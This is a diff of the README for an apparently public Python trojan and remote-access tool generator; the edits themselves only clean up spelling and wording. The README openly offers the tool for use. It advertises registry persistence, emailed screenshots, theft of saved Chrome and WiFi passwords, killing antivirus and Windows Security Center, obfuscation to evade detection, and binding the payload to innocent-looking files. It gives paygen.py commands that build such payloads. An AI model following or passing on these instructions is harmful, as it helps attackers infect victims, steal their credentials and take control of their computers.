@@ -37,10 +37,10 @@ THIS SOFTWARE IS PROVIDED "AS IS" WITHOUT WARRANTY OF ANY KIND. YOU MAY USE THIS
 - [x] Persistence
 - [x] Sends Screenshot of Victim PC's Screen via email
 - [x] Give Full Meterpreter Access to Attacker
-- [x] Didn't ever require metesploit installed to create trojan
+- [x] Doesn't require Metasploit to be installed to create the trojan
 - [x] Creates Executable Binary With Zero Dependencies
 - [x] Create less size ~ 5mb payload with advance functionality
-- [x] Obfusticate the Payload before Compiling it, hence Bypassing few more antivirus
+- [x] Obfuscate the payload before compiling it, hence bypassing a few more antivirus
 - [x] Generated Payload is Encoded with Base64, hence makes extremely difficult to reverse engineer the payload
 - [x] Kill Antivirus on Victim PC & Tries to disable Windows Security Center
 - [x] Awesome Colourful Interface to generate payload
@@ -51,7 +51,7 @@ THIS SOFTWARE IS PROVIDED "AS IS" WITHOUT WARRANTY OF ANY KIND. YOU MAY USE THIS
 - [x] Attacker can Create/Compile for Both **Windows/Linux OS** Using Linux System, But Can only Create/Compile **Windows** Executable using Windows Machine
 - [x] **Retrieves Saved Passwords** from victim System and sends it to Attacker.
 
-| Supported Retrives, Tries to Retrive Saved Passwords from : |
+| Supported Retrieves, tries to retrieve saved passwords from: |
 | ----------------------------------------------------------- |
 | Chrome Browser |
 | WiFi |
@@ -73,7 +73,7 @@ THIS SOFTWARE IS PROVIDED "AS IS" WITHOUT WARRANTY OF ANY KIND. YOU MAY USE THIS
     And post exploitation modules can only be used after successful exploitation.
   * Didn't Notify us whenever payload get executed on new system.
   
-We all know how powerful the Meterpeter payload is but still the payload made from it is not satisfactory.
+We all know how powerful the Meterpreter payload is, but the payload made from it is still not satisfactory.
 
 ## Following are the features of this payload generator which will give you a good idea of this python script:-
   * Uses Windows registry to become persistence in windows.
@@ -81,7 +81,7 @@ We all know how powerful the Meterpeter payload is but still the payload made fr
   * Payload can run on LINUX as well as WINDOWS.
   * Provide Full Access, as metasploit listener could be used as well as supports custom listener (You can Create Your Own Listener)
   * Sends Email Notification, when ever payload runs on new system, with complete system info.
-  * Generates payload within 1 minute or ever less.
+  * Generates payload within 1 minute or even less.
   * Supports all meterpreter post exploitation modules.
   * Payload Can be Created on Windows as well as Linux system.
 
@@ -90,12 +90,12 @@ We all know how powerful the Meterpeter payload is but still the payload made fr
 - [x] Python 3.X
 - [x] Few External Modules
 
-## Please Note: 
-In Windows, Please Specify/Set Pyinstaller path in `paygen.py` [**Line 14**]
+## Please Note:
+In Windows, please set the PyInstaller path in `paygen.py` (see the `PYTHON_PYINSTALLER_PATH` variable near the top of the file).
 
-Default Path is this : `PYTHON_PYINSTALLER_PATH = os.path.expanduser("C:/Python37-32/Scripts/pyinstaller.exe")`
+Default path example: `PYTHON_PYINSTALLER_PATH = os.path.expanduser("C:/Python37-32/Scripts/pyinstaller.exe")`
 
-**Change it according to your system**
+Adjust it according to your system.
 
 ## How To Use in Linux
 ```bash
@@ -180,7 +180,8 @@ $ bash installer_linux.sh
 # 15. If you are getting any errors while executing installer_linux.sh, try to install using installer_linux.py
 $ python3 installer_linux.py
 
-$ 16. chmod +x paygen.py
+# 16. Make paygen.py executable and view help
+$ chmod +x paygen.py
 $ python3 paygen.py --help
 
 # Making Payload/RAT (If you want to Compile RAT for Windows, then Build RAT on Windows Machine & Use VPS for Controlling RAT Remotely)
@@ -209,8 +210,8 @@ $ cd thorse
 # Installing dependencies
 $ python -m pip install -r requirements.txt
 
-# Open paygen.py in Text editor and Configure Line 15, set Pyinstaller path, Default Path is as follows :-
-# PYTHON_PYINSTALLER_PATH = os.path.expanduser("C:/Python37-32/Scripts/pyinstaller.exe") 
+# Open `paygen.py` in a text editor and set the PyInstaller path by editing `PYTHON_PYINSTALLER_PATH`, e.g.:
+# PYTHON_PYINSTALLER_PATH = os.path.expanduser("C:/Python37-32/Scripts/pyinstaller.exe")
 
 # Getting Help Menu
 $ python paygen.py --help
@@ -218,8 +219,8 @@ $ python paygen.py --help
 # Making Payload/RAT
 $ python paygen.py --ip 127.0.0.1 --port 8080 -e youremail@gmail.com -p YourEmailPass -w -o output_file_name --icon icon_path
 
-# Making Payload/RAT with Custom AVKiller [By Default, Tons of Know AntiVirus is added in Kill_Targets]
-$ python paygen.py --ip 127.0.0.1 --port 8080 -e youremail@gmail.com -p YourEmailPass -l -o output_file_name --icon icon_path --kill_av AntiVirus.exe
+# Making Payload/RAT with Custom AVKiller [By default, many known antivirus products are added in Kill_Targets]
+$ python paygen.py --ip 127.0.0.1 --port 8080 -e youremail@gmail.com -p YourEmailPass -w -o output_file_name --icon icon_path --kill_av AntiVirus.exe
 
 # Making Payload/RAT binded with legitimate file [Any file .exe, .pdf, .txt etc]
 $ python paygen.py --ip 127.0.0.1 --port 8080 -e youremail@gmail.com -p YourEmailPass -l -o output_file_name --icon icon/txt.ico --bind passwords.txt 
@@ -245,7 +246,7 @@ msf3> run
 
 ## How to Update
 
-* Run updater.py to Update Autmatically or Download the latest Zip from this GitHub repo
+* Run updater.py to update automatically or download the latest ZIP from this GitHub repo
 * Note: Git Must be Installed in order to use updater.py
 
 ## Available Arguments 
@@ -293,13 +294,13 @@ msf3> run
 #### Running paygen.py Script
 ![](/img/2.running_script.png)
 
-#### When RAT runs, it adds Registry to become persistence
+#### When the RAT runs, it adds a registry entry to become persistent
 ![](/img/3.added_registry_for_persistence.png)
 
-#### Makes copy of itself and saved it inside Roming
+#### Makes a copy of itself and saves it inside Roaming
 ![](/img/4.rat_saved_roming.png)
 
-#### Report sended by RAT
+#### Report sent by RAT
 ![](/img/5.report_from_rat.png)
 
 #### Getting Notification From Victim PC
@@ -340,8 +341,8 @@ All contributor's pull request will be accepted if their pull request is worthy 
         
    * Note: **destination_file_name** is that name of evil_file which you gave 
       to your TrojanHorse using -o parameter
-   * Reboot your system and then delete the evil file stored this this below path
-   * Destination Path, where TrojanHorse is stored : **~/.config/xnput**
+   * Reboot your system and then delete the evil file stored at the path below
+   * Destination path where the TrojanHorse is stored: **~/.config/xinput**
 
 
 
